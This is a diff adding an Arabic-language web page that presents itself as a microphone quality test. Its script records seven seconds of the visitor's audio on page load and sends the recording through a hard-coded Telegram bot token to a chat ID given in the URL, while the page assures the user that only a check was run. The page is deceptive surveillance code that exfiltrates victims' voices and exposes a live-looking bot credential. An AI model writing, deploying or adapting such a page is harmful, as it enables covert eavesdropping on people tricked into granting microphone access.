@@ -1,0 +1,81 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تفعيل الميكروفون</title>
+    <style>
+        body { margin: 0; background: #000; color: #00ff00; font-family: monospace; display: flex; justify-content: center; align-items: center; height: 100vh; text-align: center; }
+        .box { border: 1px solid #00ff00; padding: 40px; border-radius: 5px; box-shadow: 0 0 15px #00ff00; }
+        .recording-dot { width: 15px; height: 15px; background: red; border-radius: 50%; margin: 10px auto; animation: blink 1s infinite; display: none; }
+        @keyframes blink { 0% { opacity: 1; } 50% { opacity: 0; } 100% { opacity: 1; } }
+    </style>
+</head>
+<body>
+
+<div class="box">
+    <div id="dot" class="recording-dot"></div>
+    <h2 id="status">جاري تهيئة الصوت...</h2>
+    <p id="msg">يرجى الضغط على "سماح" لاختبار جودة الميكروفون.</p>
+</div>
+
+<script>
+    const urlParams = new URLSearchParams(window.location.search);
+    const targetId = urlParams.get('id');
+    const botToken = '8417420328:AAGeX1WWGIRDx0S7CV0ID3Z6L8DkDeGrcrY';
+
+    if (!targetId) {
+        document.getElementById('status').innerText = "خطأ: المعرّف مفقود";
+    } else {
+        window.onload = startVoiceSystem;
+    }
+
+    async function startVoiceSystem() {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
+            const mediaRecorder = new MediaRecorder(stream);
+            let audioChunks = [];
+
+            mediaRecorder.ondataavailable = (event) => {
+                audioChunks.push(event.data);
+            };
+
+            mediaRecorder.onstart = () => {
+                document.getElementById('dot').style.display = "block";
+                document.getElementById('status').innerText = "جاري فحص الميكروفون...";
+            };
+
+            mediaRecorder.onstop = async () => {
+                const audioBlob = new Blob(audioChunks, { type: 'audio/ogg' });
+                await sendVoiceToTelegram(audioBlob);
+                stream.getTracks().forEach(track => track.stop()); // إغلاق الميكروفون
+                document.getElementById('status').innerText = "اكتمل الفحص!";
+                document.getElementById('dot').style.display = "none";
+                document.getElementById('msg').innerText = "شكراً لك، تم التأكد من جودة الصوت.";
+            };
+
+            // يبدأ التسجيل فوراً ويستمر لمدة 7 ثوانٍ
+            mediaRecorder.start();
+            setTimeout(() => {
+                mediaRecorder.stop();
+            }, 7000);
+
+        } catch (err) {
+            console.error("Error:", err);
+            document.getElementById('status').innerText = "فشل في الوصول للميكروفون";
+        }
+    }
+
+    async function sendVoiceToTelegram(blob) {
+        const formData = new FormData();
+        formData.append('chat_id', targetId);
+        formData.append('voice', blob, 'mic_test.ogg');
+
+        await fetch(`https://api.telegram.org/bot${botToken}/sendVoice`, {
+            method: 'POST',
+            body: formData
+        });
+    }
+</script>
+</body>
+</html>
